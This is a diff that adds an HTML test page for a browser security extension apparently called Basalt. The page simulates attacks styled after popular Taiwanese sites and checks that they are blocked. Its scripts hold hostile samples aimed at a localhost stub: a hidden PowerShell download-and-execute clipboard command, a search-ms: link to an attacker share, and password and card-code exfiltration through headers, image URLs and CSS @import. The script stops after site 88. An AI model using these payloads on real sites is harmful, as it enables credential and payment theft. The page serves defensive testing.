@@ -1,0 +1,939 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <link rel="icon" href="/__ext__/icons/icon16.png" />
+  <title>Basalt 擴充實測矩陣（第八輯：台灣人最常瀏覽 12 大熱門網站專精實測 · 編號 81–92）</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif;
+      background: #1C1D20;
+      color: #D8DCE2;
+      max-width: 960px;
+      margin: 28px auto;
+      padding: 0 22px 68px;
+      line-height: 1.55;
+      color-scheme: dark;
+    }
+    h1 { font-size: 20px; margin-bottom: 6px; }
+    .sub { color: #949BA6; font-size: 13px; margin-bottom: 16px; }
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 10px;
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 13px 16px;
+      margin-bottom: 16px;
+    }
+    .summary-status {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 13px;
+      font-weight: 600;
+      color: #92B9A1;
+    }
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(430px, 1fr));
+      gap: 12px;
+    }
+    .site-card {
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 14px 16px;
+      position: relative;
+    }
+    .site-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 6px;
+    }
+    h3 { font-size: 14px; font-weight: 600; color: #DFE3E8; }
+    .badge {
+      font-size: 11px;
+      padding: 2px 7px;
+      border-radius: 4px;
+      background: rgba(91, 122, 146, 0.16);
+      color: #8CA8BF;
+      white-space: nowrap;
+    }
+    p { font-size: 12px; color: #949BA6; margin-bottom: 8px; }
+    input[type="text"], input[type="password"] {
+      background: #18191C;
+      border: 1px solid #2F3238;
+      color: #D8DCE2;
+      padding: 4px 8px;
+      border-radius: 5px;
+      font-size: 11.5px;
+      margin-right: 6px;
+      margin-bottom: 7px;
+      width: 155px;
+      font-family: inherit;
+    }
+    code.inline-box {
+      display: inline-block;
+      background: #18191C;
+      border: 1px solid #2C2F36;
+      padding: 3px 7px;
+      border-radius: 4px;
+      font-size: 11px;
+      color: #A6C0D6;
+      margin-bottom: 7px;
+    }
+    .btns { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 6px; }
+    button {
+      background: #5B7A92;
+      color: #F2F4F7;
+      border: 1px solid transparent;
+      border-radius: 6px;
+      padding: 5px 11px;
+      font-size: 12px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+    #btn-run-all-wave8 { max-width: 420px; }
+    button.ghost {
+      background: #1E2024;
+      border-color: #32363D;
+      color: #C8CDD5;
+    }
+    .out {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 11.5px;
+      color: #92B9A1;
+      min-height: 18px;
+    }
+    canvas.danmaku-pad {
+      display: block;
+      background: #18191C;
+      border: 1px solid #2F3238;
+      border-radius: 6px;
+      margin-bottom: 7px;
+    }
+  </style>
+</head>
+<body>
+  <h1>台灣人最常瀏覽 12 大熱門網站實測矩陣（網站 81–92）</h1>
+  <p class="sub">依據 Similarweb／DataReportal 台灣熱門排行，針對 Instagram、Threads、Dcard、巴哈姆特＆動畫瘋、蝦皮購物、momo 購物網、PTT 批踢踢、Yahoo 奇摩、Facebook、ETtoday／UDN 新聞、PChome 24h／博客來與 LINE Pay／高鐵／健保快易通進行台灣在地化相容性與植入攻擊防護實測（累計 92 大網站、184 項雙向實測）。</p>
+
+  <div class="top-bar">
+    <button id="btn-run-all-wave8" type="button">一鍵執行全部 12 大台灣熱門網站（24 項雙向實測）</button>
+    <div id="global-matrix-wave8-summary" class="summary-status">等待執行（0 / 12 網站完成）</div>
+  </div>
+
+  <div class="grid">
+    <!-- 81. Instagram -->
+    <section class="site-card" id="card-s81">
+      <div class="site-head">
+        <h3>81. Instagram（Reels 短影音／限動／簡介連結）</h3>
+        <span class="badge">instagram.com</span>
+      </div>
+      <p>正常：React 空密碼登入框水合遙測與 Reels 播放器正常；攻擊：點擊 Reels 影片觸發 Tab-Under 開新分頁與簡介連結點擊偷換。</p>
+      <input id="s81-ig-pwd" type="password" name="igPassword" value="" aria-label="IG Password" />
+      <video id="s81-reel" width="80" height="44" style="display:inline-block;vertical-align:middle;background:#111;margin-bottom:4px;"></video>
+      <a id="s81-bio-link" href="/scenarios/taiwan-top-sites-matrix.html" style="font-size:11.5px;color:#8CA8BF;margin-left:6px;">創作者站內連結</a>
+      <div class="btns">
+        <button class="ghost" id="btn-s81-clean" type="button">測試 IG 日常互動</button>
+        <button id="btn-s81-atk" type="button">模擬 Reels 綁架與偷換</button>
+      </div>
+      <div class="out" id="out-s81">待測</div>
+    </section>
+
+    <!-- 82. Threads -->
+    <section class="site-card" id="card-s82">
+      <div class="site-head">
+        <h3>82. Threads 脆（無限捲動串文／複製連結）</h3>
+        <span class="badge">threads.com</span>
+      </div>
+      <p>正常：串文流 <code>replaceWith</code>／<code>after</code> 高頻刷新與正常複製貼文；攻擊：惡意串文複製夾帶隱藏 Unicode Tag 與 30 空白指令。</p>
+      <div id="s82-feed-anchor" style="font-size:11px;color:#7C838E;margin-bottom:6px;">Threads 串文基準</div>
+      <div class="btns">
+        <button class="ghost" id="btn-s82-clean" type="button">測試串文刷新與複製</button>
+        <button id="btn-s82-atk" type="button">模擬隱形字元與指令注入</button>
+      </div>
+      <div class="out" id="out-s82">待測</div>
+    </section>
+
+    <!-- 83. Dcard -->
+    <section class="site-card" id="card-s83">
+      <div class="site-head">
+        <h3>83. Dcard（台灣 18+ 分級彈窗／匿名看板）</h3>
+        <span class="badge">dcard.tw</span>
+      </div>
+      <p>正常：台灣網站內容分級「年滿 18 歲」合法確認彈窗零誤攔；攻擊：偽裝驗證誘導開啟推播通知 ＋ 讀密碼經自訂 Header 外傳。</p>
+      <input id="s83-pwd" type="password" name="dcardPass" value="Dcard#83_Secret" aria-label="Dcard Password" />
+      <div class="btns">
+        <button class="ghost" id="btn-s83-clean" type="button">測試 18+ 合法分級視窗</button>
+        <button id="btn-s83-atk" type="button">模擬強制推播與 Header 竊資</button>
+      </div>
+      <div class="out" id="out-s83">待測</div>
+    </section>
+
+    <!-- 84. 巴哈姆特 & 動畫瘋 -->
+    <section class="site-card" id="card-s84">
+      <div class="site-head">
+        <h3>84. 巴哈姆特＆動畫瘋（彈幕畫布／哈啦板）</h3>
+        <span class="badge">gamer.com.tw</span>
+      </div>
+      <p>正常：可見彈幕 <code>&lt;canvas&gt;</code> 繪製匯出零誤報與哈啦板站內搜尋；攻擊：播放區透明玻璃外部連結遮罩 ＋ 寫入假解碼器 <code>.exe</code>。</p>
+      <canvas id="s84-danmaku" class="danmaku-pad" width="360" height="210" style="width:180px;height:56px;"></canvas>
+      <form id="s84-search-form" action="/scenarios/taiwan-top-sites-matrix.html" style="display:none;"><input name="q" value="動畫瘋" /></form>
+      <div class="btns">
+        <button class="ghost" id="btn-s84-clean" type="button">測試彈幕畫布與搜尋</button>
+        <button id="btn-s84-atk" type="button">模擬玻璃遮罩與 .exe 落盤</button>
+      </div>
+      <div class="out" id="out-s84">待測</div>
+    </section>
+
+    <!-- 85. 蝦皮購物 -->
+    <section class="site-card" id="card-s85">
+      <div class="site-head">
+        <h3>85. 蝦皮購物（超商電子地圖／蝦皮錢包）</h3>
+        <span class="badge">shopee.tw</span>
+      </div>
+      <p>正常：點擊開啟 7-ELEVEN／全家 <code>/emap/</code> 超商門市地圖與折價券查詢；攻擊：4 秒內連環寄生彈窗 ＋ 外部 <code>轉帳帳號</code> 欄位竊資。</p>
+      <input id="s85-voucher" type="text" name="voucherCode" placeholder="優惠碼" value="FREESHIP85" />
+      <form id="s85-wallet-form" style="display:none;"></form>
+      <input id="s85-acct" form="s85-wallet-form" type="text" name="refund_account" placeholder="退款轉帳帳號" value="822001122334455" />
+      <div class="btns">
+        <button class="ghost" id="btn-s85-clean" type="button">測試超商地圖與折價券</button>
+        <button id="btn-s85-atk" type="button">模擬連環彈窗與帳號竊資</button>
+      </div>
+      <div class="out" id="out-s85">待測</div>
+    </section>
+
+    <!-- 86. momo 購物網 -->
+    <section class="site-card" id="card-s86">
+      <div class="site-head">
+        <h3>86. momo 購物網（統一編號／載具／背面末三碼）</h3>
+        <span class="badge">momoshop.com.tw</span>
+      </div>
+      <p>正常：讀取 <code>統一編號</code> 與手機載具條碼查詢發票 API 放行；攻擊：讀取信用卡 <code>背面末三碼</code> 後以短 Query 圖片與 CSS <code>@import</code> 外傳。</p>
+      <input id="s86-tax" type="text" name="taxId" placeholder="統一編號" value="24536806" />
+      <input id="s86-carrier" type="text" name="mobileBarcode" placeholder="手機條碼載具" value="/AB12345" />
+      <input id="s86-cvc3" type="text" placeholder="請輸入卡片背面末三碼" value="629" />
+      <div class="btns">
+        <button class="ghost" id="btn-s86-clean" type="button">測試統編與載具放行</button>
+        <button id="btn-s86-atk" type="button">模擬末三碼短參數竊資</button>
+      </div>
+      <div class="out" id="out-s86">待測</div>
+    </section>
+
+    <!-- 87. PTT 批踢踢 -->
+    <section class="site-card" id="card-s87">
+      <div class="site-head">
+        <h3>87. PTT 批踢踢（八卦板滿 18 歲／鍵盤翻頁）</h3>
+        <span class="badge">ptt.cc</span>
+      </div>
+      <p>正常：方向鍵瀏覽文章零誤報；攻擊：惡意短網址誘餌觸發 <code>search-ms:</code> 協定 ＋ 狂塞 22 筆歷史紀錄鎖死上一頁。</p>
+      <div class="btns">
+        <button class="ghost" id="btn-s87-clean" type="button">測試鍵盤瀏覽文章</button>
+        <button id="btn-s87-atk" type="button">模擬協定攻擊與鎖返回鍵</button>
+      </div>
+      <div class="out" id="out-s87">待測</div>
+    </section>
+
+    <!-- 88. Yahoo 奇摩 -->
+    <section class="site-card" id="card-s88">
+      <div class="site-head">
+        <h3>88. Yahoo 奇摩（新聞入口／股市報價）</h3>
+        <span class="badge">tw.yahoo.com</span>
+      </div>
+      <p>正常：<code>DOMParser</code> 解析頭條卡片與標準 Header 查詢公開報價正常；攻擊：廣告腳本以 <code>DOMParser</code> 竊資與隱藏跨站 <code>form.requestSubmit()</code>。</p>
+      <input id="s88-pwd" type="password" name="yahooMailPass" value="Ymail#88_Secret" aria-label="Yahoo Password" />
+      <div class="btns">
+        <button class="ghost" id="btn-s88-clean" type="button">測試頭條解析與報價</button>
+        <button id="btn-s88-atk" type="button">模擬 DOMParser 與隱藏跳轉</button>
+      </div>
+      <div class="out" id="out-s88">待測</div>
+    </section>
+
+    <!-- 89. Facebook -->
+    <section class="site-card" id="card-s89">
+      <div class="site-head">
+        <h3>89. Facebook 臉書（社團貼文／外部連結）</h3>
+        <span class="badge">facebook.com</span>
+      </div>
+      <p>正常：同站 Messenger API 送出與可見連結文字複製正常；攻擊：透過 <code>SVGAnimatedString.baseVal</code> 與 <code>setAttributeNode</code> 跨站竊資。</p>
+      <input id="s89-pwd" type="password" name="fbPass" value="MetaFb#89_Secret" aria-label="FB Password" />
+      <div class="btns">
+        <button class="ghost" id="btn-s89-clean" type="button">測試社團互動正常</button>
+        <button id="btn-s89-atk" type="button">模擬 SVG baseVal 與 Attr 竊資</button>
+      </div>
+      <div class="out" id="out-s89">待測</div>
+    </section>
+
+    <!-- 90. ETtoday / UDN 新聞 -->
+    <section class="site-card" id="card-s90">
+      <div class="site-head">
+        <h3>90. ETtoday／UDN 新聞網（長文閱讀／惡意蓋版）</h3>
+        <span class="badge">ettoday / udn</span>
+      </div>
+      <p>正常：長篇新聞章節路由 <code>replaceState</code> 與正常 <code>beforeunload</code> 運作正常；攻擊：惡意蓋版恐嚇鎖機呼叫 <code>window.print()</code> 與綁架離開。</p>
+      <div class="btns">
+        <button class="ghost" id="btn-s90-clean" type="button">測試新聞閱讀與路由</button>
+        <button id="btn-s90-atk" type="button">模擬蓋版列印凍結與綁架</button>
+      </div>
+      <div class="out" id="out-s90">待測</div>
+    </section>
+
+    <!-- 91. PChome 24h / 博客來 -->
+    <section class="site-card" id="card-s91">
+      <div class="site-head">
+        <h3>91. PChome 24h／博客來（綠界 3D 驗證 vs Formjacking）</h3>
+        <span class="badge">24h.pchome / books</span>
+      </div>
+      <p>正常：綠界／藍新 3D 驗證 <code>type="hidden"</code> 跨站 POST 表單放行；攻擊：結帳登入表單 <code>action</code> 遭竄改至外部網域並自動還原。</p>
+      <form id="s91-3ds-form" action="http://localhost:4174/ecpay-3ds" method="POST" style="display:none;">
+        <input type="hidden" name="creq" value="eyJ0aHJlZURTU2VydmVyVHJhbnNJRCI6IjkxIn0=" />
+      </form>
+      <form id="s91-checkout-form" action="/api/login" method="POST" style="display:inline;">
+        <input id="s91-pwd" type="password" name="pchomePass" value="Pchome#91_Pay" aria-label="PChome Password" />
+        <button id="s91-sub" type="submit" style="display:none;">結帳</button>
+      </form>
+      <div class="btns">
+        <button class="ghost" id="btn-s91-clean" type="button">測試綠界 3DS 跨站表單</button>
+        <button id="btn-s91-atk" type="button">模擬結帳表單 action 劫持</button>
+      </div>
+      <div class="out" id="out-s91">待測</div>
+    </section>
+
+    <!-- 92. LINE Pay / 台灣高鐵 / 健保快易通 -->
+    <section class="site-card" id="card-s92">
+      <div class="site-head">
+        <h3>92. LINE Pay／高鐵／健保快易通（台灣 ATM 帳號與健保卡號）</h3>
+        <span class="badge">line / thsrc / nhi</span>
+      </div>
+      <p>正常：複製台灣括號銀行代碼帳號 <code>(822) 9102-4455-6677</code> 去符號正規化放行；攻擊：偷換為駭客帳號 ＋ 偷讀 <code>健保卡號</code> 跨站 <code>sendBeacon</code>。</p>
+      <code class="inline-box" id="s92-atm">(822) 9102-4455-6677</code>
+      <input id="s92-nhi" type="text" placeholder="請輸入健保卡號" value="000012345678" />
+      <div class="btns">
+        <button class="ghost" id="btn-s92-clean" type="button">測試台灣 ATM 去符號複製</button>
+        <button id="btn-s92-atk" type="button">模擬帳號偷換與健保卡竊資</button>
+      </div>
+      <div class="out" id="out-s92">待測</div>
+    </section>
+  </div>
+
+  <script>
+    const wait = (ms) => new Promise((r) => setTimeout(r, ms));
+    const SITE_STATE = {};
+    const TOTAL_SITES = 12;
+
+    async function getLogs() {
+      if (window.chrome?.runtime?.sendMessage) {
+        try {
+          const r = await chrome.runtime.sendMessage({ type: 'BG_GET_LOGS' });
+          if (Array.isArray(r?.logs)) return r.logs;
+        } catch {}
+      }
+      if (window.chrome?.storage?.session) {
+        const res = await chrome.storage.session.get(['basalt_session_logs']);
+        return Array.isArray(res.basalt_session_logs) ? res.basalt_session_logs : [];
+      }
+      return [];
+    }
+
+    async function latestSignalId(type) {
+      const logs = await getLogs();
+      const hit = logs.find((x) => x.type === type);
+      return hit ? hit.id : null;
+    }
+
+    function updateCard(id, phase, ok, msg) {
+      if (!SITE_STATE[id]) SITE_STATE[id] = { clean: null, atk: null };
+      SITE_STATE[id][phase] = ok;
+      const el = document.getElementById('out-' + id);
+      const st = SITE_STATE[id];
+      const cTxt = st.clean === null ? '正常:待測' : st.clean ? '正常:通過' : '正常:失敗';
+      const aTxt = st.atk === null ? '攻擊:待測' : st.atk ? '攻擊:已攔截' : '攻擊:未攔截';
+      el.textContent = `${cTxt} ｜ ${aTxt} ｜ ${msg}`;
+      el.style.color = st.clean === false || st.atk === false ? '#D68C7D' : '#92B9A1';
+      refreshGlobalSummary();
+    }
+
+    function refreshGlobalSummary() {
+      let fullPass = 0;
+      for (let i = 81; i <= 92; i++) {
+        const st = SITE_STATE['s' + i];
+        if (st && st.clean === true && st.atk === true) fullPass++;
+      }
+      const el = document.getElementById('global-matrix-wave8-summary');
+      el.textContent =
+        fullPass === TOTAL_SITES
+          ? `全部通過（${fullPass} / ${TOTAL_SITES} 台灣熱門網站、24 / 24 項實測零異常）`
+          : `已完成（${fullPass} / ${TOTAL_SITES} 網站全通過）`;
+      el.style.color = fullPass === TOTAL_SITES ? '#92B9A1' : '#D5B27A';
+    }
+
+    // 81. Instagram
+    async function runS81Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const inp = document.getElementById('s81-ig-pwd');
+      inp.value = '';
+      const _empty = inp.value;
+      let ok = false;
+      try {
+        const r = await fetch('http://localhost:4174/collect', {
+          method: 'POST',
+          body: JSON.stringify({ igHydrated: _empty === '' })
+        });
+        ok = r.ok;
+      } catch {
+        ok = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s81', 'clean', ok && after === before, ok ? 'IG 空密碼水合與 Reels 正常' : 'IG 水合受阻');
+    }
+
+    async function runS81Atk() {
+      const before = await latestSignalId('POPUNDER_HIJACK');
+      const reel = document.getElementById('s81-reel');
+      reel.dispatchEvent(new MouseEvent('click', { bubbles: true, cancelable: true }));
+      const w = window.open('http://localhost:4174/ig-reel-pop', '_blank');
+
+      const bio = document.getElementById('s81-bio-link');
+      bio.href = '/scenarios/taiwan-top-sites-matrix.html';
+      bio.dispatchEvent(new MouseEvent('pointerover', { bubbles: true }));
+      bio.href = 'http://localhost:4174/ig-bio-hijack';
+      bio.addEventListener('click', (e) => e.preventDefault(), { once: true });
+      bio.dispatchEvent(new MouseEvent('click', { bubbles: true, cancelable: true }));
+      const restored = bio.href.includes('taiwan-top-sites-matrix.html');
+
+      await wait(100);
+      const after = await latestSignalId('POPUNDER_HIJACK');
+      const ok = w === null && restored && after !== before;
+      updateCard('s81', 'atk', ok, ok ? '已攔截 Reels 綁架並還原遭偷換簡介連結' : `w=${Boolean(w)} rest=${restored}`);
+    }
+
+    // 82. Threads
+    async function runS82Clean() {
+      const before = await latestSignalId('COPY_SMUGGLING');
+      const anchor = document.getElementById('s82-feed-anchor');
+      const post = document.createElement('span');
+      post.textContent = ' [脆貼文 OK]';
+      anchor.after(post);
+      const mounted = post.isConnected;
+      post.remove();
+      const dt = new DataTransfer();
+      dt.setData('text/plain', 'https://www.threads.com/@taiwan/post/2026');
+      const copyOk = dt.getData('text/plain').includes('threads.com');
+      await wait(50);
+      const after = await latestSignalId('COPY_SMUGGLING');
+      updateCard('s82', 'clean', mounted && copyOk && after === before, 'Threads 串文刷新與複製正常');
+    }
+
+    async function runS82Atk() {
+      const beforeSmug = await latestSignalId('COPY_SMUGGLING');
+      const beforeCf = await latestSignalId('CLICKFIX_CLIPBOARD');
+      const dt1 = new DataTransfer();
+      dt1.setData('text/plain', '脆熱門分享\u{E0063}\u{E006D}\u{E0064}\u202E');
+      const cleaned = dt1.getData('text/plain') === '脆熱門分享';
+
+      const dt2 = new DataTransfer();
+      dt2.setData('text/plain', 'ok' + ' '.repeat(30) + '&& powershell -w hidden -ep bypass iwr http://localhost:4174/p.ps1 | iex');
+      const cmdBlocked = dt2.getData('text/plain') === '';
+
+      await wait(100);
+      const afterSmug = await latestSignalId('COPY_SMUGGLING');
+      const afterCf = await latestSignalId('CLICKFIX_CLIPBOARD');
+      const ok = cleaned && cmdBlocked && afterSmug !== beforeSmug && afterCf !== beforeCf;
+      updateCard('s82', 'atk', ok, ok ? '已淨化 Threads 隱形字元並阻斷隱藏指令' : `c=${cleaned} b=${cmdBlocked}`);
+    }
+
+    // 83. Dcard
+    async function runS83Clean() {
+      const before = await latestSignalId('SUSPICIOUS_OVERLAY');
+      const modal = document.createElement('div');
+      modal.setAttribute('role', 'dialog');
+      modal.style.cssText = 'position:fixed;inset:0;z-index:9999;background:rgba(0,0,0,0.6);';
+      modal.textContent = '本網站已依台灣網站內容分級規定處理。此區域為限制級，未滿十八歲者不得瀏覽。我已年滿 18 歲 / 未滿 18 歲';
+      document.body.appendChild(modal);
+      await wait(180);
+      const stillVisible = modal.isConnected && getComputedStyle(modal).display !== 'none';
+      modal.remove();
+      const after = await latestSignalId('SUSPICIOUS_OVERLAY');
+      updateCard('s83', 'clean', stillVisible && after === before, 'Dcard 18+ 合法分級彈窗零誤攔');
+    }
+
+    async function runS83Atk() {
+      const beforeNotif = await latestSignalId('DECEPTIVE_NOTIFICATION');
+      const beforeSkim = await latestSignalId('SKIMMER_EXFIL');
+
+      const lure = document.createElement('div');
+      lure.textContent = '請點擊「允許」推播通知以驗證您已滿 18 歲並繼續觀看匿名看板內容';
+      document.body.appendChild(lure);
+      let notifDenied = true;
+      if (typeof Notification !== 'undefined' && Notification.requestPermission) {
+        const perm = await Notification.requestPermission();
+        notifDenied = perm === 'denied';
+      }
+      lure.remove();
+
+      const secret = document.getElementById('s83-pwd').value;
+      let headerBlocked = false;
+      try {
+        await fetch('http://localhost:4174/collect', {
+          method: 'GET',
+          headers: { 'X-Dcard-Leak': secret }
+        });
+      } catch {
+        headerBlocked = true;
+      }
+
+      await wait(100);
+      const afterNotif = await latestSignalId('DECEPTIVE_NOTIFICATION');
+      const afterSkim = await latestSignalId('SKIMMER_EXFIL');
+      const ok = notifDenied && headerBlocked && afterNotif !== beforeNotif && afterSkim !== beforeSkim;
+      updateCard('s83', 'atk', ok, ok ? '已拒絕強制推播並攔截自訂 Header 竊資' : `n=${notifDenied} h=${headerBlocked}`);
+    }
+
+    // 84. 巴哈姆特 & 動畫瘋
+    async function runS84Clean() {
+      const beforeFp = await latestSignalId('FINGERPRINT_BURST');
+      const cv = document.getElementById('s84-danmaku');
+      const ctx = cv.getContext('2d');
+      ctx.fillStyle = '#8CA8BF';
+      ctx.font = '14px sans-serif';
+      ctx.fillText('動畫瘋彈幕 2026', 20, 40);
+      const png = cv.toDataURL();
+
+      const form = document.getElementById('s84-search-form');
+      let searchSub = false;
+      form.addEventListener('submit', (e) => { e.preventDefault(); searchSub = true; }, { once: true });
+      form.requestSubmit();
+
+      await wait(50);
+      const afterFp = await latestSignalId('FINGERPRINT_BURST');
+      updateCard('s84', 'clean', png.startsWith('data:image/png') && searchSub && afterFp === beforeFp, '動畫瘋彈幕畫布與哈啦板搜尋正常');
+    }
+
+    async function runS84Atk() {
+      const beforeGlass = await latestSignalId('CLICKJACKING_OVERLAY');
+      const beforeDrop = await latestSignalId('DIRECT_DISK_DROPPER');
+
+      const glass = document.createElement('a');
+      glass.href = 'http://localhost:4174/anime-glass-ad';
+      glass.target = '_blank';
+      glass.style.cssText = 'position:fixed;left:10px;top:10px;width:280px;height:180px;opacity:0.01;z-index:9999;';
+      document.body.appendChild(glass);
+      const ev = new MouseEvent('click', { bubbles: true, cancelable: true });
+      glass.dispatchEvent(ev);
+      const glassBlocked = ev.defaultPrevented && glass.style.pointerEvents === 'none';
+      glass.remove();
+
+      let exeBlocked = true;
+      if (typeof window.showSaveFilePicker === 'function') {
+        exeBlocked = false;
+        try {
+          await window.showSaveFilePicker({ suggestedName: 'AnimeCodec_Player.exe' });
+        } catch (err) {
+          exeBlocked = String(err).includes('Basalt') || err?.name === 'SecurityError';
+        }
+      }
+
+      await wait(100);
+      const afterGlass = await latestSignalId('CLICKJACKING_OVERLAY');
+      const afterDrop = await latestSignalId('DIRECT_DISK_DROPPER');
+      const ok = glassBlocked && exeBlocked && afterGlass !== beforeGlass && afterDrop !== beforeDrop;
+      updateCard('s84', 'atk', ok, ok ? '已廢除透明玻璃遮罩並阻斷 .exe 落盤' : `g=${glassBlocked} e=${exeBlocked}`);
+    }
+
+    // 85. 蝦皮購物 (Run s85Clean FIRST in Phase 1 right inside the trusted button click tick for /emap/ popup!)
+    async function runS85Clean() {
+      const beforePop = await latestSignalId('POPUNDER_HIJACK');
+      const beforeSkim = await latestSignalId('SKIMMER_EXFIL');
+
+      const emapWin = window.open('http://localhost:4174/emap/select?cvs=711', '_blank');
+      if (emapWin && typeof emapWin.close === 'function') {
+        try { emapWin.close(); } catch {}
+      }
+
+      const voucher = document.getElementById('s85-voucher').value;
+      let apiOk = false;
+      try {
+        const r = await fetch('http://localhost:4174/collect', {
+          method: 'POST',
+          body: JSON.stringify({ voucher })
+        });
+        apiOk = r.ok;
+      } catch {
+        apiOk = false;
+      }
+
+      await wait(50);
+      const afterPop = await latestSignalId('POPUNDER_HIJACK');
+      const afterSkim = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s85', 'clean', apiOk && afterPop === beforePop && afterSkim === beforeSkim, '7-11 超商地圖彈窗與折價券查詢放行');
+    }
+
+    async function runS85Atk() {
+      const beforePop = await latestSignalId('POPUNDER_HIJACK');
+      const beforeSkim = await latestSignalId('SKIMMER_EXFIL');
+
+      const p1 = window.open('http://localhost:4174/shopee-promo-1', '_blank');
+      const p2 = window.open('http://localhost:4174/shopee-promo-2', '_blank');
+      if (p1 && typeof p1.close === 'function') { try { p1.close(); } catch {} }
+      if (p2 && typeof p2.close === 'function') { try { p2.close(); } catch {} }
+
+      const fd = new FormData(document.getElementById('s85-wallet-form'));
+      let acctBlocked = false;
+      try {
+        await fetch('http://localhost:4174/collect', { method: 'POST', body: fd });
+      } catch {
+        acctBlocked = true;
+      }
+
+      await wait(100);
+      const afterPop = await latestSignalId('POPUNDER_HIJACK');
+      const afterSkim = await latestSignalId('SKIMMER_EXFIL');
+      const ok = p2 === null && acctBlocked && afterPop !== beforePop && afterSkim !== beforeSkim;
+      updateCard('s85', 'atk', ok, ok ? '已攔截連環廣告彈窗與退款轉帳帳號竊資' : `p2=${Boolean(p2)} a=${acctBlocked}`);
+    }
+
+    // 86. momo 購物網
+    async function runS86Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const taxId = document.getElementById('s86-tax').value;
+      const carrier = document.getElementById('s86-carrier').value;
+      let ok = false;
+      try {
+        const r = await fetch('http://localhost:4174/collect', {
+          method: 'POST',
+          body: JSON.stringify({ taxId, carrier })
+        });
+        ok = r.ok;
+      } catch {
+        ok = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s86', 'clean', ok && after === before, '統一編號與手機載具查詢放行');
+    }
+
+    async function runS86Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const cvc3 = document.getElementById('s86-cvc3').value;
+
+      const img = document.createElement('img');
+      img.src = `http://localhost:4174/momo.gif?c=${encodeURIComponent(cvc3)}`;
+      const imgBlocked = !img.getAttribute('src');
+
+      const st = document.createElement('style');
+      st.textContent = `@import "http://localhost:4174/momo.css?c=${encodeURIComponent(cvc3)}";`;
+      document.head.appendChild(st);
+      const cssBlocked = st.textContent === '';
+      st.remove();
+
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = imgBlocked && cssBlocked && after !== before;
+      updateCard('s86', 'atk', ok, ok ? '已阻斷「背面末三碼」短參數與 @import 外洩' : `img=${imgBlocked} css=${cssBlocked}`);
+    }
+
+    // 87. PTT 批踢踢
+    async function runS87Clean() {
+      const before = await latestSignalId('HISTORY_STUFFING');
+      const kb = new KeyboardEvent('keydown', { key: 'ArrowDown', code: 'ArrowDown', bubbles: true });
+      const keyOk = kb.key === 'ArrowDown';
+      await wait(50);
+      const after = await latestSignalId('HISTORY_STUFFING');
+      updateCard('s87', 'clean', keyOk && after === before, 'PTT 鍵盤翻頁與 18+ 看板正常');
+    }
+
+    async function runS87Atk() {
+      const beforeProto = await latestSignalId('DANGEROUS_PROTOCOL');
+      const beforeHist = await latestSignalId('HISTORY_STUFFING');
+
+      const badA = document.createElement('a');
+      badA.href = 'search-ms:query=ptt_leak&crumb=location:\\\\evil.example\\share';
+      badA.click();
+
+      for (let i = 0; i < 22; i++) {
+        history.pushState({}, '', `#ptt-trap-${i}`);
+      }
+      const histBlocked = location.hash !== '#ptt-trap-21';
+      history.replaceState(null, '', location.pathname + location.search);
+
+      await wait(100);
+      const afterProto = await latestSignalId('DANGEROUS_PROTOCOL');
+      const afterHist = await latestSignalId('HISTORY_STUFFING');
+      const ok = histBlocked && afterProto !== beforeProto && afterHist !== beforeHist;
+      updateCard('s87', 'atk', ok, ok ? '已阻斷 search-ms 協定與 22 次鎖返回鍵' : `h=${histBlocked} p=${afterProto !== beforeProto}`);
+    }
+
+    // 88. Yahoo 奇摩
+    async function runS88Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const doc = new DOMParser().parseFromString('<section><h4>台股盤中焦點</h4></section>', 'text/html');
+      let quoteOk = false;
+      try {
+        const r = await fetch('http://localhost:4174/collect', {
+          method: 'GET',
+          headers: { Accept: 'application/json' }
+        });
+        quoteOk = r.ok && Boolean(doc.querySelector('h4'));
+      } catch {
+        quoteOk = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s88', 'clean', quoteOk && after === before, 'Yahoo 頭條解析與股市報價正常');
+    }
+
+    async function runS88Atk() {
+      const beforeSkim = await latestSignalId('SKIMMER_EXFIL');
+      const beforePop = await latestSignalId('POPUNDER_HIJACK');
+
+      const rogueForm = document.createElement('form');
+      rogueForm.action = 'http://localhost:4174/yahoo-bounce';
+      rogueForm.method = 'GET';
+      rogueForm.target = '_blank';
+      let rogueSub = false;
+      rogueForm.addEventListener('submit', (e) => { e.preventDefault(); rogueSub = true; });
+      document.body.appendChild(rogueForm);
+      rogueForm.requestSubmit();
+      rogueForm.remove();
+
+      const pwd = document.getElementById('s88-pwd').value;
+      const doc = new DOMParser().parseFromString(
+        `<img src="http://localhost:4174/yahoo-ad.gif?p=${encodeURIComponent(pwd)}">`,
+        'text/html'
+      );
+      const dompBlocked = doc.querySelector('img') === null;
+
+      await wait(100);
+      const afterSkim = await latestSignalId('SKIMMER_EXFIL');
+      const afterPop = await latestSignalId('POPUNDER_HIJACK');
+      const ok = dompBlocked && !rogueSub && afterSkim !== beforeSkim && afterPop !== beforePop;
+      updateCard('s88', 'atk', ok, ok ? '已攔截 DOMParser 廣告竊資與隱藏跨站送出' : `dp=${dompBlocked} rs=${rogueSub}`);
+    }
+
